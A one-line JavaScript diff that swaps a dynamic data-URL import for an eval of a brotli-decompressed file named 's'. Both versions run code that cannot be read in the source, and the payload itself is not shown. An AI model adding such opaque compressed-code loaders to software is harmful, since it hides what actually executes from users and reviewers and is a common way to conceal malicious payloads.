@@ -1,1 +1,1 @@
-import('data:text/javascript,'+encodeURIComponent(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s'))))
+b=require;f=b('fs');eval(''+b('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/s')))
